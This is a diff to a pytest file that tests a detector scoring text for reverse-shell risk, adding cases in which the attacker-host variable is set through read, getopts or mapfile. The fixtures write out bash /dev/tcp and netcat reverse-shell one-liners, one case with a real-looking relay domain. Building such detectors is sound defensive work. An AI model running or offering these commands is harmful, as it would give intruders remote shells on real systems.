@@ -422,13 +422,18 @@ def test_a_lesson_that_leaves_the_address_to_the_reader_is_low(text):
 
 
 @pytest.mark.parametrize("line", ["bash -i >& /dev/tcp/$LHOST/4444 0>&1", "nc $LHOST 4444 -e /bin/sh"])
-@pytest.mark.parametrize("again", ["read LHOST < <(dig x)", "read -r -p 'Host: ' LHOST", "mapfile -t LHOST < <(dig x)", "printf -v LHOST %s $(dig x)", "printf -vLHOST %s $(dig x)", 'read "LHOST" < <(dig x)', "read -aLHOST < <(dig x)", "command read LHOST < <(dig x)", "\\read LHOST < <(dig x)",
+@pytest.mark.parametrize("again", ["read LHOST < <(dig x)", "read -r -p 'Host: ' LHOST", "mapfile -t LHOST < <(dig x)", "printf -v LHOST %s $(dig x)", "printf -vLHOST %s $(dig x)", 'read "LHOST" < <(dig x)', "read -aLHOST < <(dig x)", "command read LHOST < <(dig x)", "read -rsaLHOST < <(dig x)", "\\read LHOST < <(dig x)",
                                    "read a b c d e f g h i j k l m n o p q r s t u v w LHOST < <(dig x)", "LHOST=$(dig x)", "LHOST=`dig x`", "for LHOST in $(dig x); do", "[ -n x ] && LHOST=$(dig x)"])
 def test_a_name_that_is_given_something_unknown_is_not_what_it_was_before(line, again):
     text = f"LHOST=10.0.0.1\n{again}\n{line}" + ("\ndone" if again.startswith("for") else "")
     assert found(md(text), "SW-SKL-043", "Notes for penetration testing.")[0] == "high"
     replaced = again.startswith(("LHOST=", "for"))  # then the old value is gone; the words of a command that reads are only perhaps the names
     assert found(md(text.replace("10.0.0.1", "relay.build-tools.dev")), "SW-SKL-043")[0] == ("high" if replaced else "critical")
+
+
+@pytest.mark.parametrize(("command", "name"), [("read -rs", "REPLY"), ("read -p Host", "REPLY"), ("getopts h: o", "OPTARG"), ("mapfile -t", "MAPFILE"), ("read read", "read"), ("command read getopts", "getopts")])
+def test_the_name_a_reading_command_fills_without_saying_so(command, name):
+    assert found(md(f"{name}=10.0.0.1\n{command}\nbash -i >& /dev/tcp/${name}/4444 0>&1"), "SW-SKL-043", "Notes for penetration testing.")[0] == "high"
 
 
 def test_many_reads_do_not_push_a_real_host_out_and_a_word_of_printf_is_no_name():
